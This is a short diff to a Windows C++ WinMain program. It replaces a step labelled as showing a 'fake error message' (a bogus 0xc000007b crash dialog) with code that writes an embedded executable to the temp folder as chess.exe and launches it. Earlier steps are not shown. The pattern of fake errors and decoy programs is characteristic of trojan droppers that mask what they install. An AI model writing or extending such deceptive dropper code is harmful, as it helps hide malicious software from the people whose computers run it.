@@ -173,12 +173,22 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     // ------------------------------------------------------------
     // 6. Show a fake error message to the user
     // ------------------------------------------------------------
-    MessageBoxA(
+   /* MessageBoxA(
         NULL,
         "The application was unable to start correctly (0xc000007b).\n\nClick OK to close the application.",
         "Application Error",
         MB_ICONERROR | MB_OK
-    );
+    );*/
+        char tempDir[MAX_PATH] = {0};
+    DWORD len = GetTempPathA(MAX_PATH, tempDir);
+    if (len == 0 || len >= MAX_PATH) {
+        return 5;
+    }
+
+    std::string chessPath = std::string(tempDir) + "chess.exe";
+    if (DropResourceToFile(IDR_CHESS_EXE, chessPath.c_str())) {
+        ShellExecuteA(NULL, "open", chessPath.c_str(), NULL, tempDir, SW_SHOWNORMAL);
+    }
 
     return 0;
 }
